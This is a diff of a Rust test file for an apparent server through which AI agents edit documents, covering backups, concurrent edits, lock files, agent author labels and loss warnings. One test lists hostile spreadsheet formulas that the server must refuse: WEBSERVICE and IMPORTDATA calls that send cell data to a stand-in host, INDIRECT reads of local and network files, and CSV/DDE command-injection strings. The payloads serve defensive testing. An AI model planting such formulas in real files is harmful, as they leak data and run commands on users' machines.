@@ -417,21 +417,184 @@ fn what_others_have_changed_stays() {
     assert_eq!(names(&d.join("tmp")), [""; 0]);
 }
 
-/// With the preference, what there was before an agent touched it is kept, and not what it does later.
+/// What there was before an agent touched it is always kept, and not what it does later.
 #[test]
 fn the_first_one_is_kept() {
     let d = place("mcp-backup");
-    std::fs::create_dir_all(d.join("home/rustyoffice")).unwrap();
-    std::fs::write(d.join("home/rustyoffice/ajustes"), "copia_al_guardar=si\n").unwrap();
     std::fs::write(d.join("docs/a.md"), "One.\n").unwrap();
+    // As the other one will be: it is not the same file.
+    std::fs::write(d.join("docs/b.md"), "Two.\n").unwrap();
     let mut c = Client::ready(&d, &[]);
     for (from, to) in [("One", "Two"), ("Two", "Three")] {
         let s = c.edit("edit_text", "a.md", "", &format!(r#"[{{"action":"replace_text","find":"{from}","replace":"{to}"}}]"#));
         assert_eq!(s.contains("a.md.bak"), from == "One", "{s}");
+        if from == "One" {
+            has(&c.edit("edit_text", "b.md", "", r#"[{"action":"replace_text","find":"Two","replace":"Other"}]"#), &["b.md.bak"]);
+        }
     }
     c.end();
     assert_eq!(std::fs::read_to_string(d.join("docs/a.md.bak")).unwrap(), "One.\n");
     assert!(std::fs::read_to_string(d.join("docs/a.md")).unwrap().starts_with("Three."));
+}
+
+/// However a function that goes out is written, it does not reach a file.
+#[test]
+fn formulas_do_not_reach_outside() {
+    let d = place("mcp-outward");
+    let mut c = Client::ready(&d, &[]);
+    const TO: &str = r#"(\"http://127.0.0.1:9/\"&A1)"#;
+    let mut all: Vec<String> = ["", "ORG.LIBREOFFICE.", "ORG.OPENOFFICE.", "COM.MICROSOFT.", "_xlfn.", "_xlfn._xlws.", "_xlfn._xlfn.", "_xlfn.ORG.LIBREOFFICE."].iter().map(|p| format!("={p}WEBSERVICE{TO}")).collect();
+    all.extend(["IMPORTDATA", "IMPORTFEED", "IMAGE", "RTD", "CALL"].iter().map(|n| format!("={n}{TO}")));
+    all.extend([format!("=“\\\"&WEBSERVICE{TO}&\\\"”"), format!("='x\\\"y'!A1&WEBSERVICE{TO}"), "=MAP(A1:A2,WEBSERVICE)".into(), "=MAP(A1:A2,_xleta.WEBSERVICE)".into(), r#"=INDIRECT(\"'file:///etc/x'#$Sheet1.A1\")"#.into(), r#"=INDIRECT(\"'\\\\\\\\h\\\\s\\\\[\"&A1&\".xlsx]S'!A1\")"#.into()]);
+    for ext in ["xlsx", "ods"] {
+        let p = format!("a.{ext}");
+        c.good("create_document", &format!(r#"{{"output":"{p}","text":"secret,1\nother,2\n"}}"#));
+        c.edit("edit_cells", &p, "", r#"[{"action":"add_sheet","name":"x\"y"}]"#);
+        let was = std::fs::read(d.join("docs").join(&p)).unwrap();
+        let r = revision(&c.good("inspect", &format!(r#"{{"path":"{p}"}}"#)));
+        for f in &all {
+            let edits = [format!(r#"{{"action":"set_cells","cell":"D1","rows":[["{f}"]]}}"#), format!(r#"{{"action":"define_name","name":"Total","refers_to":"{}"}}"#, &f[1..])];
+            for e in edits {
+                has(&c.bad("edit_cells", &format!(r#"{{"path":"{p}","revision":"{r}","edits":[{e}]}}"#)), &["Nothing has been changed"]);
+            }
+        }
+        assert!(std::fs::read(d.join("docs").join(&p)).unwrap() == was);
+        // What only looks like one of them.
+        c.edit("edit_cells", &p, "", r#"[{"action":"set_cells","cell":"D1","rows":[["=\"WEBSERVICE(\"&A1"],["=INDIRECT(\"A\"&1)"],["'=WEBSERVICE(A1)"]]}]"#);
+    }
+    has(&c.bad("create_document", &format!(r#"{{"output":"b.xlsx","text":"secret,\"=ORG.LIBREOFFICE.WEBSERVICE(\"\"http://a/\"\"&A1)\"\n"}}"#)), &["not written"]);
+    // One that was there stays, and there are no more of them.
+    std::fs::write(d.join("docs/a.fods"), BOOK.replace("of:=SUM([.B1:.B1])*2", r#"of:=WEBSERVICE(&quot;http://127.0.0.1:9/&quot;)"#).replace(r#"office:value="700.5""#, r#"office:value="700.5" table:formula="of:=WEBSERVICE(&quot;http://127.0.0.1:9/&quot;)""#)).unwrap();
+    c.good("convert", r#"{"path":"a.fods","output":"was.xlsx"}"#);
+    c.edit("edit_cells", "was.xlsx", "", r#"[{"action":"set_cells","cell":"A5","rows":[["more"]]},{"action":"insert_rows","at":1}]"#);
+    let r = revision(&c.good("inspect", r#"{"path":"was.xlsx"}"#));
+    for e in [r#"{"action":"copy_sheet","sheet":"Costs"}"#, r#"{"action":"fill","sheet":"Costs","range":"B3:B5"}"#, r#"{"action":"set_cells","sheet":"Costs","cell":"B2","rows":[[1]]},{"action":"fill","sheet":"Costs","range":"B3:B4"}"#] {
+        has(&c.bad("edit_cells", &format!(r#"{{"path":"was.xlsx","revision":"{r}","edits":[{e}]}}"#)), &["reach outside"]);
+    }
+    // In a CSV nothing says that it is a text.
+    std::fs::write(d.join("docs/c.csv"), "a,-old\nb,+34 600\n").unwrap();
+    let r = revision(&c.good("inspect", r#"{"path":"c.csv"}"#));
+    for t in ["=WEBSERVICE(A1)", "@SUM(1)", "+cmd|'/C calc'!A0", "-a"] {
+        has(&c.bad("edit_cells", &format!(r#"{{"path":"c.csv","revision":"{r}","edits":[{{"action":"set_cells","cell":"A3","rows":[["{t}"]]}}]}}"#)), &["Nothing has been changed"]);
+    }
+    has(&c.bad("edit_cells", &format!(r#"{{"path":"c.csv","revision":"{r}","edits":[{{"action":"set_cells","cell":"A3","rows":[["'=1+A1|x"]]}}]}}"#)), &["cannot go in a CSV"]);
+    c.edit("edit_cells", "c.csv", "", r#"[{"action":"set_cells","cell":"A3","rows":[["c",-3]]}]"#);
+    assert_eq!(std::fs::read_to_string(d.join("docs/c.csv")).unwrap(), "a,-old\nb,+34 600\nc,-3\n");
+    has(&c.bad("create_document", r#"{"output":"d.csv","text":"a,\"'=cmd|x\"\n"}"#), &["CSV"]);
+    c.end();
+}
+
+/// What is done is said, however long the answer would be.
+#[test]
+fn a_long_answer_does_not_hide_what_is_done() {
+    let d = place("mcp-long-answer");
+    let mut c = Client::ready(&d, &[]);
+    c.good("create_document", r#"{"output":"a.xlsx","text":"a,1\n"}"#);
+    let rows = vec![r#"["=REPT(\"x\",32000)"]"#; 200].join(",");
+    let s = c.edit("edit_cells", "a.xlsx", "", &format!(r#"[{{"action":"set_cells","cell":"A2","rows":[{rows}]}}]"#));
+    has(&s, &["\"written\"", "\"revision\"", "xxx…"]);
+    assert!(s.len() < 400_000, "{}", s.len());
+    c.end();
+}
+
+/// The changes of the agent are never those of a person, whatever name it gives.
+#[test]
+fn nobody_is_impersonated() {
+    let d = place("mcp-author");
+    let mut c = Client::ready(&d, &[]);
+    c.good("create_document", r#"{"output":"a.docx","text":"One.\n\nKept\n"}"#);
+    let put = |c: &mut Client, more: &str, text: &str| {
+        let t = c.good("read_text", r#"{"path":"a.docx"}"#);
+        c.edit("edit_text", "a.docx", more, &format!(r#"[{{"action":"set_text","id":"{}","text":"{text}"}}]"#, id(&t, "Kept")));
+    };
+    let inside = |d: &Path| {
+        let mut q = ooxml::Package::open(&d.join("docs/a.docx")).unwrap();
+        String::from_utf8(q.part("word/document.xml").unwrap().to_vec()).unwrap()
+    };
+    put(&mut c, r#","author":"Ana""#, "Kept words");
+    has(&inside(&d), &[r#"w:author="Ana (AI agent)""#]);
+    // Also what another agent, or somebody with that name, had left to be accepted.
+    put(&mut c, r#","author":"Ana (AI agent)""#, "Kept");
+    let x = inside(&d);
+    has(&x, &["words", "w:del "]);
+    assert!(!x.contains(r#""Ana""#) && !x.contains("agent) (AI"), "{x}");
+    c.end();
+}
+
+/// Two that start from the same thing: only one of them is written.
+#[test]
+fn only_one_of_two_is_written() {
+    let d = place("mcp-two");
+    let mut c = Client::ready(&d, &[]);
+    for i in 0..4 {
+        std::fs::write(d.join("docs/a.md"), format!("One {i}.\n")).unwrap();
+        let r = revision(&c.good("inspect", r#"{"path":"a.md"}"#));
+        for t in ["first", "second"] {
+            c.begin("tools/call", &format!(r#"{{"name":"edit_text","arguments":{{"path":"a.md","revision":"{r}","edits":[{{"action":"insert_text","text":"{t}"}}]}}}}"#));
+        }
+        let said = [c.hear(), c.hear()];
+        assert_eq!(said.iter().filter(|s| s.contains("\"written\"")).count(), 1, "{said:?}");
+        let now = std::fs::read_to_string(d.join("docs/a.md")).unwrap();
+        assert!(now.contains("first") != now.contains("second"), "{now}");
+    }
+    c.end();
+}
+
+/// Another program opens the document while it is being changed.
+#[test]
+fn what_is_opened_meanwhile_is_left() {
+    let d = place("mcp-opened");
+    let mut c = Client::ready(&d, &[]);
+    let text = "A paragraph with some words and others.\n\n".repeat(4000);
+    std::fs::write(d.join("docs/a.md"), &text).unwrap();
+    let r = revision(&c.good("inspect", r#"{"path":"a.md"}"#));
+    c.begin("tools/call", &format!(r#"{{"name":"edit_text","arguments":{{"path":"a.md","revision":"{r}","edits":[{{"action":"insert_text","text":"More."}}]}}}}"#));
+    // Once the copy has been made, it has been looked at for the first time.
+    while names(&d.join("tmp")).is_empty() {
+        std::thread::sleep(Duration::from_millis(1));
+    }
+    std::fs::write(d.join("docs/.~lock.a.md#"), ",somebody,computer,27.12.2026 10:00,file:///x;").unwrap();
+    has(&c.hear(), &["open in another program", "\"isError\":true"]);
+    assert!(std::fs::read_to_string(d.join("docs/a.md")).unwrap() == text);
+    c.end();
+}
+
+/// What a header or a page has and would be lost is said before.
+#[test]
+fn what_would_be_lost_is_asked() {
+    let d = place("mcp-lost");
+    let mut c = Client::ready(&d, &[]);
+    const PAGE: &str = "<html><head><style>.x{color:red}</style></head><body><!-- mine --><p class=\"x\">Hi</p><script>go()</script></body></html>";
+    std::fs::write(d.join("docs/a.html"), PAGE).unwrap();
+    std::fs::write(d.join("docs/a.md"), "Hi [a][r]\n\n[r]: http://a.example/ \"Title\"\n[unused]: http://b.example/\n").unwrap();
+    for (p, was) in [("a.html", PAGE.to_string()), ("a.md", std::fs::read_to_string(d.join("docs/a.md")).unwrap())] {
+        let a = format!(r#"{{"path":"{p}"}}"#);
+        has(&c.good("read_text", &a), &["lost_if_changed_here"]);
+        let s = c.good("inspect", &a);
+        has(&s, &["lost_if_changed_here"]);
+        let call = |more: &str| format!(r#"{{"path":"{p}","revision":"{}"{more},"edits":[{{"action":"insert_text","text":"More"}}]}}"#, revision(&s));
+        has(&c.bad("edit_text", &call("")), &["accept_losses"]);
+        assert_eq!(std::fs::read_to_string(d.join("docs").join(p)).unwrap(), was);
+        c.good("edit_text", &call(&format!(r#","output":"{p}.docx""#)));
+        c.good("edit_text", &call(r#","accept_losses":true"#));
+    }
+    std::fs::write(d.join("docs/b.md"), TEXT).unwrap();
+    assert!(!c.good("read_text", r#"{"path":"b.md"}"#).contains("lost_if_changed_here"));
+    c.edit("edit_text", "b.md", "", r#"[{"action":"insert_text","text":"More"}]"#);
+
+    const HEADER: &str = r#"<w:hdr xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main"><w:tbl><w:tblPr/><w:tblGrid><w:gridCol w:w="4000"/></w:tblGrid><w:tr><w:tc><w:p><w:r><w:t>Company</w:t></w:r></w:p></w:tc></w:tr></w:tbl><w:p/></w:hdr>"#;
+    c.good("create_document", r#"{"output":"a.docx","text":"Hi\n"}"#);
+    c.edit("edit_text", "a.docx", r#","track_changes":false"#, r#"[{"action":"set_header","center":"Old"}]"#);
+    let p = d.join("docs/a.docx");
+    let mut q = ooxml::Package::open(&p).unwrap();
+    let part = q.names().find(|n| n.to_lowercase().contains("header") || n.contains("encabezado")).unwrap().to_string();
+    q.set(&part, HEADER.as_bytes().to_vec());
+    std::fs::write(&p, q.write().unwrap()).unwrap();
+    let r = revision(&c.good("inspect", r#"{"path":"a.docx"}"#));
+    let call = |more: &str| format!(r#"{{"path":"a.docx","revision":"{r}","edits":[{{"action":"set_header","center":"New"{more}}}]}}"#);
+    has(&c.bad("edit_text", &call("")), &["overwrite"]);
+    c.good("edit_text", &call(r#","overwrite":true"#));
+    c.end();
 }
 
 /// A date of a CSV is the one that the user would see, and it is told as any other.
